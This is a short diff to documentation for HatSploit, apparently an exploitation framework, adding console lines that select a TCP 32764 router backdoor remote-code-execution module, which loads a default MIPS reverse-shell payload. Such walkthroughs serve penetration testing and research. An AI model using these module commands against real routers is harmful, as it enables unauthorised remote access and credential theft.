@@ -14,6 +14,8 @@ HatSploit has few exploits that trigger backdoor and extracts credentials or exe
 First, we need to select this module in HatSploit and configure options.
 
 ```
+(hsf)> use exploit/linux/multi/32764_code_execution
+[*] Using default payload linux/mipsbe/shell_reverse_tcp...
 (hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> show options
  
 Module Options (exploit/linux/multi/32764_code_execution):
